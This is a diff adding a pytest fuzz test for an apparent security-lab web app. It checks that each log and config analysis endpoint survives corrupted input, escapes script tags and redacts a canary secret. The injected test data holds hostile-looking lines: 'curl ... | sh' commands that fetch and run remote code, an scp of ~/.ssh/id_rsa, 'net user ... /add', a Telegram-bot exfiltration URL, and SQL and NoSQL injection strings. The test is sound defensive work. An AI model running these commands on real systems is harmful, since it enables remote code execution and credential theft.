@@ -1,0 +1,102 @@
+"""예제를 무작위로 망가뜨려 넣어도 오류 없이 답하고, 비밀 값은 끝까지 가리는지 본다."""
+
+import json
+import random
+import subprocess
+import sys
+
+import pytest
+from test_pcap_auto import client, send  # noqa: F401
+
+from lab import cache_tool, csp_log, https_tool, mime_tool, referrer_tool, frame_tool, filename_tool, route_tool, param_tool, number_tool, anchor_tool, cors_tool, cookie_tool, sbom_tool, passkey_tool, sigma_tool, account_tool, app_log, audit_log, run_log, history_log, case_study2, case_study4, cloud_log, command_tool, container_tool, db_log, dns_log, proxy_log, dns_tool, extension_tool, fire_log, waf_log, header_tool, log_check, login_log, mail_log, perm_tool, random_tool, libs_tool, repo_tool, key_tool, mcp_tool, backup_tool, webroot_tool, mailserver_tool, nameserver_tool, share_tool, ssh_tool, sudo_tool, unit_tool, dbgrant_tool, ctlog_tool, process_tool, ghrepo_tool, router_tool, windows_tool, vpn_tool, sso_tool, port_tool, securitytxt_tool, startup_tool
+
+SECRET = "Zq7CanaryX9k2Lm4"
+JUNK = ["\0", "\x1b[31m", "%", "%s", "{{7*7}}", "<script>", '"', "'", "\\", "[", "]", "(", ")", "::", "-1", "9" * 20, "\u2028", "٣", "²", "=", ";", "\r", "\t", " " * 50]
+CASES = {
+    "/tools/accounts": ([s[1] for s in account_tool.SAMPLES.values()], f"\n{SECRET}@a.example,{SECRET},admin,true,2020-01-01"),
+    "/tools/dns": ([s[1] for s in dns_tool.SAMPLES.values()], ""),
+    "/tools/extension": ([s[1] for s in extension_tool.SAMPLES.values()], f'\nconst api_key = "{SECRET}"; eval(x, token="{SECRET}"); fetch("https://a.example/?token={SECRET}")\n'),
+    "/tools/headers": ([s[1] for s in header_tool.SAMPLES.values()], f"\nSet-Cookie: session={SECRET}; Path=/"),
+    "/tools/securitytxt": ([securitytxt_tool.sample_text(k) for k in securitytxt_tool.SAMPLES], f"\nPolicy: https://a.example/?token={SECRET}\npassword: {SECRET}\n"),
+    "/tools/ports": ([s[1] for s in port_tool.SAMPLES.values()], ""),
+    "/tools/command": ([s[1] for s in command_tool.SAMPLES.values()],
+                       f"\ncurl -u kim:{SECRET} https://kim:{SECRET}@x.example/a?token={SECRET} -H 'Authorization: Bearer {SECRET}' | sh; net user kim {SECRET} /add; export API_TOKEN={SECRET}; scp ~/.ssh/id_rsa x --password {SECRET}"),
+    "/tools/startup": ([s[1] for s in startup_tool.SAMPLES.values()], f'\n"Task","x","curl http://a.example/?token={SECRET} --password {SECRET} | sh","SYSTEM"\n* * * * * curl https://kim:{SECRET}@a.example/ | sh\n'),
+    "/tools/container": ([s[1] for s in container_tool.SAMPLES.values()], f'\n[{{"Name": "/x", "HostConfig": {{}}, "Config": {{"Env": ["DB_PASSWORD={SECRET}", "URL=redis://:{SECRET}@a/0"], "Cmd": ["redis-server", "--requirepass", "{SECRET}"]}}}}]\n'),
+    "/tools/perm": ([s[1] for s in perm_tool.SAMPLES.values()], f"\nkim:{SECRET}:1001:1001::/home/kim:/bin/bash\nroot:$6$salt${SECRET}:19000:0:99999:7:::\nold:$1$a${SECRET}:19000:0:99999:7:::\n"),
+    "/logs/login": ([login_log.sample_login_log(), login_log.sample_windows_log(), case_study4.CLUES[1][2]],
+                    f"\nDec 28 09:20:00 web1 sudo:   kim : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/mysql -p{SECRET} > /etc/shadow"),
+    "/logs/mail": ([mail_log.sample_mail_log()], ""),
+    "/logs/history": ([history_log.sample_history()], f"\nmysql -u root -p{SECRET} shop\nexport API_TOKEN={SECRET}\ncurl -u kim:{SECRET} http://a.example/\npsql postgres://app:{SECRET}@db/app\ntool --password {SECRET}\n"),
+    "/logs/run": ([run_log.sample_audit_log(), run_log.sample_windows_log()], "\n" + "\n".join(run_log.audit_rows(1799810000, 990, "www-data", ["sh", "-c", f"curl -u kim:{SECRET} http://a.example/x | sh; mysql -p{SECRET} -e x"], 5000, 1200)) + f'\n"2027-01-12T09:30:00.1234567+09:00","4688","mina","C:\\cmd.exe","C:\\net.exe","net user helper {SECRET} /add","","",""\n'),
+    "/logs/app": ([app_log.sample_app_log()], f"\n2027-01-12 14:00:00,000 INFO audit what=login user='kim' password={SECRET} token='{SECRET}' ok=False ip=203.0.113.9\n"),
+    "/logs/audit": ([audit_log.sample_github_log(), audit_log.sample_kube_log()], "\n" + audit_log.kube_row("2027-01-14T16:50:00", "mina", "203.0.113.9", "create", "pods/exec", "shop", "db-0", command=("mysql", f"-p{SECRET}"), body={"env": SECRET}) + "\n" + audit_log.github_row("2027-01-14T16:50:00", "mina", "203.0.113.9", "public_key.create", "shop", hashed_token=SECRET, key=SECRET, read_only="false") + "\n"),
+    "/logs/database": ([db_log.sample_pg_log(), db_log.sample_my_log()], f"\n2026-12-28 09:35:52.120 UTC [400] shop@shop 10.0.0.20 LOG:  statement: select * from users where name = '{SECRET}' or 1=1 -- '{SECRET}'"),
+    "/logs/proxy": ([proxy_log.sample_proxy_log()], f"\n1838858472.080 80 10.0.0.5 TCP_MISS/200 500 GET http://198.51.100.9/a.exe?token={SECRET}&password={SECRET} - HIER_DIRECT/198.51.100.9 text/html\n1838858472.080 80 10.0.0.5 TCP_MISS/200 500 POST http://api.telegram.org/bot12345678:{SECRET}/send - HIER_DIRECT/198.51.100.9 text/html\n"),
+    "/logs/dns": ([dns_log.sample_dns_log()], ""),
+    "/logs/firewall": ([fire_log.sample_fire_log(), fire_log.sample_flow_log()], ""),
+    "/logs/waf": ([waf_log.sample_waf_log(), waf_log.sample_waf_log().replace("ARGS:sort", "ARGS:password")], "\n" + waf_log.waf_row("2026-12-28 12:00:00", "203.0.113.66", "GET", f"/login?token={SECRET}", 403, [(942100, "SQL", "attack-sqli", "ARGS:password", SECRET), (942100, "SQL", "attack-sqli", "REQUEST_BODY", f"password={SECRET}")], 10)),
+    "/tools/random": ([s[1] for s in random_tool.samples().values()], f"\n{SECRET}"),
+    "/tools/repo": ([repo_tool.SAMPLE], f'\n=== .envrc ===\ncurl -H "Authorization: Bearer {SECRET}" https://a.example/x | sh\n'),
+    "/tools/vpn": ([vpn_tool.sample_wg(), vpn_tool.SAMPLE_OVPN], f"\n<key>\n-----BEGIN PRIVATE KEY-----\n{SECRET}\n-----END PRIVATE KEY-----\n</key>\n<auth-user-pass>\nkim\n{SECRET}\n</auth-user-pass>\n"),
+    "/tools/dbgrant": ([dbgrant_tool.sample_dbgrant()], f"\nGRANT USAGE ON *.* TO `kim`@`%` IDENTIFIED BY PASSWORD '{SECRET}'\n"),
+    "/tools/ghrepo": ([ghrepo_tool.sample_ghrepo()], f'\n[{{"type":"Repository","id":1,"active":true,"events":["push"],"config":{{"url":"http://a:{SECRET}@x.example/{SECRET}?k={SECRET}"}}}}]\n'),
+    "/tools/ctlog": ([ctlog_tool.sample_ctlog()], f'\n[{{"issuer_name":"O=x","name_value":"kim:{SECRET}@a.example","not_before":"2026-01-01T00:00:00","serial_number":"{SECRET}"}}]\n'),
+    "/logs/csp": ([csp_log.sample_csp_log()], "\n" + csp_log.row(f"https://shop.example/a?token={SECRET}&password={SECRET}", "script-src", f"https://kim:{SECRET}@x.example/a.js?token={SECRET}", sample=f"password={SECRET}") + "\n"),
+    "/tools/anchor": ([anchor_tool.SAMPLE, "/((((a/\nb", "(a+)+$\naaaa", "/^" + "[a-z]?" * 49 + "$/i\n" + "a" * 200, "/a/zz\na"], "/^password={SECRET}$/\npassword={SECRET}".replace("{SECRET}", SECRET)),
+    "/tools/number": ([number_tool.SAMPLE, "9" * 500, "1e99999\n-0\n\0\n²"], "password={SECRET}\n1e9".replace("{SECRET}", SECRET)),
+    "/tools/params": ([param_tool.SAMPLE, "a[b][]=1&a=2&a[25]=3&%zz=;", '{"a": {"$ne": [1, 2]}, "A": NaN, "a": 99999999999999999999}'], "POST /a?token={SECRET}&token=1 HTTP/1.1\n\npassword={SECRET}&password[$ne]={SECRET}&api_key={SECRET};b".replace("{SECRET}", SECRET)),
+    "/tools/route": ([route_tool.SAMPLE, "GET /a HTTP/1.1\n<Location \"/admin\">\nRequire all denied\n</Location>\nProxyPass / http://a/\n"], "GET /Admin?token={SECRET} HTTP/1.1\n\nserver {\n  set $key {SECRET};\n  location /admin { deny all; }\n  location / { proxy_pass http://u:{SECRET}@a; }\n}\n".replace("{SECRET}", SECRET)),
+    "/tools/filename": ([filename_tool.SAMPLE], "Content-Disposition: form-data; name=\"password\"\n\n{SECRET}\nContent-Disposition: form-data; name=\"f\"; filename=\"a.php.jpg\"\nContent-Type: image/jpeg\n\n{SECRET}\n".replace("{SECRET}", SECRET)),
+    "/tools/frame": ([frame_tool.SAMPLE], "GET /reset/{SECRET}?token={SECRET} HTTP/1.1\nHost: a.example\n\nHTTP/1.1 200 OK\nPermissions-Policy: camera=*\n\n<iframe src=\"https://b.example/{SECRET}?k={SECRET}\" allow=\"camera *\"></iframe><iframe srcdoc=\"{SECRET}\"></iframe>".replace("{SECRET}", SECRET)),
+    "/tools/referrer": ([referrer_tool.SAMPLE], "GET /reset/{SECRET}?token={SECRET} HTTP/1.1\nHost: a.example\nReferrer-Policy: unsafe-url\n\nHTTP/1.1 200 OK\n\n<img src=\"https://b.example/{SECRET}?k={SECRET}\"><a href=\"https://c.example/\" referrerpolicy=\"unsafe-url\">".replace("{SECRET}", SECRET)),
+    "/tools/mime": ([mime_tool.SAMPLE], "GET /files/1?token={SECRET} HTTP/1.1\nCookie: sid={SECRET}\n\nHTTP/1.1 200 OK\nSet-Cookie: sid={SECRET}\n\n<script>{SECRET}</script>".replace("{SECRET}", SECRET)),
+    "/tools/https": ([https_tool.SAMPLE], "GET /a?token={SECRET} HTTP/1.1\nHost: a.example\nCookie: sid={SECRET}\n\nHTTP/1.1 301 X\nSet-Cookie: sid={SECRET}\nLocation: https://a.example/?token={SECRET}\n\nHTTP/1.1 200 OK\n".replace("{SECRET}", SECRET)),
+    "/tools/cache": ([cache_tool.SAMPLE], "GET /me HTTP/1.1\nHost: a.example\nCookie: sid={SECRET}\nAuthorization: Bearer {SECRET}\n\nHTTP/1.1 200 OK\nCache-Control: public, max-age=60\nSet-Cookie: sid={SECRET}\nAge: 3\n".replace("{SECRET}", SECRET)),
+    "/tools/cors": ([cors_tool.SAMPLE], "\nGET /api HTTP/1.1\nHost: a.example\nOrigin: https://b.example\nCookie: sid={SECRET}\nAuthorization: Bearer {SECRET}\n\nHTTP/1.1 200 OK\nAccess-Control-Allow-Origin: https://b.example\n".replace("{SECRET}", SECRET)),
+    "/tools/cookie": ([cookie_tool.SAMPLE], "\nSet-Cookie: sid={SECRET}; Path=/\nSet-Cookie: role={SECRET}; Secure\n".replace("{SECRET}", SECRET)),
+    "/tools/sbom": ([sbom_tool.sample()], f'\n{{"bomFormat": "CycloneDX", "specVersion": "1.6", "components": [{{"name": "a", "version": "1", "purl": "pkg:npm/a@1?download_url=http://kim:{SECRET}@a.example/a.tgz"}}]}}\n'),
+    "/tools/passkey": ([passkey_tool.sample()], f'\n{{"challenge": "AAAA", "rpId": "https://kim:{SECRET}@a.example/", "allowCredentials": []}}\n'),
+    "/tools/sigma": ([sigma_tool.SAMPLE], f"\n    extra:\n        CommandLine|contains: 'tool --password {SECRET} https://a:{SECRET}@b.example/'\n"),
+    "/tools/process": ([process_tool.sample_process()], f"\n   999       1 kim                Mon Dec 14 09:12:03 2026  0.0 /opt/app --password {SECRET} --url https://a:{SECRET}@b.example/\n"),
+    "/tools/router": ([router_tool.sample_router(), router_tool.GOOD], f"\nconfig wifi-iface\n    option ssid 'x'\n    option encryption 'psk2'\n    option key '{SECRET}'\n"),
+    "/tools/windows": ([windows_tool.sample_windows()], f"\nHKEY_LOCAL_MACHINE\\SOFTWARE\n    AutoAdminLogon    REG_SZ    1\n    DefaultPassword    REG_SZ    {SECRET}\n\nMountPoint : C:\nProtectionStatus : Off\nRecoveryPassword : {SECRET}\n"),
+    "/tools/nameserver": ([nameserver_tool.sample_nameserver()], f"\n==> /etc/bind/a.conf <==\nkey k {{ algorithm hmac-sha256; secret \"{SECRET}\"; }};\n==> /etc/bind/db.x.example <==\n@ IN SOA a b 1 1 1 1 1\n@ IN TXT \"password={SECRET}\"\n"),
+    "/tools/mailserver": ([mailserver_tool.sample_mailserver()], f"\nsmtp_sasl_password_maps = static:a:{SECRET}\npassdb {{\n  driver = static\n  args = password={SECRET} nopassword=yes\n}}\n"),
+    "/tools/share": ([share_tool.sample_share()], f"\n[x]\nroot preexec = /srv/a --password={SECRET} smb://a:{SECRET}@db/x\nvaild users = --password={SECRET}\n"),
+    "/tools/sudo": ([sudo_tool.sample_sudo()], f"\nkim ALL=(root) NOPASSWD: /srv/a --password={SECRET} postgres\\://a\\:{SECRET}@db/x\n"),
+    "/tools/unit": ([unit_tool.sample_unit()], f"\n[Service]\nEnvironment=API_KEY={SECRET}\nExecStart=/srv/a --password={SECRET} postgres://a:{SECRET}@db/x\n"),
+    "/tools/ssh": ([ssh_tool.sample_keys(), ssh_tool.SAMPLE_CONFIG], f"\n-----BEGIN OPENSSH PRIVATE KEY-----\n{SECRET}\n-----END OPENSSH PRIVATE KEY-----\ncommand=\"mysql -p{SECRET} x\" ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAA a\nHost a\n  ProxyCommand tool --password {SECRET}\n"),
+    "/tools/webroot": ([webroot_tool.sample_list()], "\n-rw-r--r-- 1 a a 5 Foo 99 2028 /var/www/html/a.php\n9999-99-99 99:99|2028-01-01 00:00|1|644|a|/x.php\n"),
+    "/tools/backup": ([s[1] for s in backup_tool.SAMPLES.values()], f"\nmysqldump -u root -p{SECRET} shop > a.sql\nexport RESTIC_PASSWORD={SECRET}\npg_dump postgres://app:{SECRET}@db/app > b.sql\nmysqldump --password={SECRET} shop | gzip > c.gz\n"),
+    "/tools/mcp": ([s[1]() for s in mcp_tool.SAMPLES.values()], f'\n{{"mcpServers": {{"a": {{"command": "npx", "args": ["b", "--api-key", "{SECRET}"], "env": {{"API_TOKEN": "{SECRET}"}}, "headers": {{"Authorization": "Bearer {SECRET}"}}}}}}}}\n'),
+    "/tools/keys": ([key_tool.sample()], f"\nAPP_PASSWORD={SECRET}\nmysql://app:{SECRET}@db.example/app\n"),
+    "/tools/sso": ([s[1] for s in sso_tool.SAMPLES.values()], f"\nhttps://a.example/cb?code={SECRET}&state={SECRET}&access_token={SECRET}\n"),
+    "/tools/libs": ([libs_tool.SAMPLE], ""),
+    "/logs/cloud": (["\n".join(json.dumps(row) for row in json.loads(cloud_log.sample_cloud_log())["Records"])],
+                    "\n" + json.dumps({"eventTime": "2027-01-12T03:00:00Z", "eventName": "CreateLoginProfile", "eventSource": "iam.amazonaws.com", "userIdentity": {"type": "IAMUser", "userName": "kim", "accessKeyId": f"AKIA{SECRET}"},
+                                       "requestParameters": {"userName": "lee", "password": SECRET}, "responseElements": {"credentials": {"sessionToken": SECRET}}, "userAgent": SECRET})),
+    "/logs/file": ([log_check.sample_log()], f'\n203.0.113.90 - - [02/Mar/2026:09:01:00 +0900] "GET /x?token={SECRET}&q=<script> HTTP/1.1" 200 1 "-" "x"'),
+    "/code": ([case_study2.CODE, case_study4.CONF], f'\nSECRET_KEY = "{SECRET}"\n'),
+}
+
+
+def broken(text, dice):
+    for _ in range(dice.randint(1, 8)):
+        at, end = dice.randrange(len(text) + 1), dice.randint(1, 20)
+        text = dice.choice([text[:at] + dice.choice(JUNK) + text[at:], text[:at] + text[at + end:], text[:at] + text[at - end:at] + text[at:]])
+    return text
+
+
+@pytest.mark.parametrize("path", CASES)
+def test_broken_samples(client, path):  # noqa: F811
+    client.application.config["PROPAGATE_EXCEPTIONS"] = True
+    dice, (samples, secret) = random.Random(7), CASES[path]
+    for _ in range(60):
+        page = send(client, path, **{"code" if path == "/code" else "text": broken(dice.choice(samples), dice) + secret})
+        assert page.status_code == 200 and "<script>" not in page.text and SECRET not in page.text
+
+
+def test_checked_code_does_not_print_warnings():
+    run = subprocess.run([sys.executable, "-c", "from lab.code_check import check_code; check_code('x = \"\\\\i\"', lang='python')"], capture_output=True, text=True, encoding="utf-8")
+    assert run.returncode == 0 and "SyntaxWarning" not in run.stderr
